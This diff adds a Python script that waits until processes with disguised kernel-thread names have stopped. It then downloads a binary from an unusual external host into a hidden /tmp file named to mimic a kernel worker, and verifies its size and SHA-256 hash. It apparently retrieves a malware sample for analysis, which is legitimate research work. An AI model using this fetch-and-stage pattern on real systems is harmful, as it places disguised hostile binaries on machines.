@@ -1,0 +1,17 @@
+import os,sys,time,subprocess,shutil
+def sh(c):
+ r=subprocess.Popen(['bash','-c',c],stdout=subprocess.PIPE,stderr=subprocess.STDOUT);return r.communicate()[0]
+def L(*a):print(' '.join(str(x) for x in a));sys.stdout.flush()
+SMP='/tmp/.kworker-u8-ac0e';URL='https://ddoo.tmptmptmpdd222.com:2083/9iexet87ydp5y7tuge4xabgmgc/kworker-u8-ac0e';H='2e84a04af99a8aea43d05ab922c935ae72fb250cb1a014328de33f5030069ea2'
+L('TS0',time.strftime('%Y-%m-%dT%H:%M:%SZ',time.gmtime()))
+busy=1
+for i in range(25):
+ p=sh('ps -eo pid,comm,args | grep -i -e kworker-u8 -e ac0e -e udev-eventd-bae0 | grep -v grep').strip();L('PSW',i,p.replace(chr(10),' | ')[:400])
+ if not p:busy=0;break
+ time.sleep(60)
+if busy:
+ L('V100_RUN_BUSY');print('===END===');sys.stdout.flush();sys.exit(0)
+r=sh('curl -sS -m 240 -o '+SMP+' -w HTTP:%{http_code}:SIZE:%{size_download} '+URL+' 2>&1').strip();L('DL',r)
+sz=sh('stat -c %s '+SMP+' 2>/dev/null').strip();sha=sh('sha256sum '+SMP+' 2>/dev/null').strip();L('SZ',sz);L('SHA',sha)
+if sz!='7804806' or H not in sha:
+ L('V100_SAMPLE_GONE');sh('rm -f '+SMP);print('===END===');sys.stdout.flush();sys.exit(0)
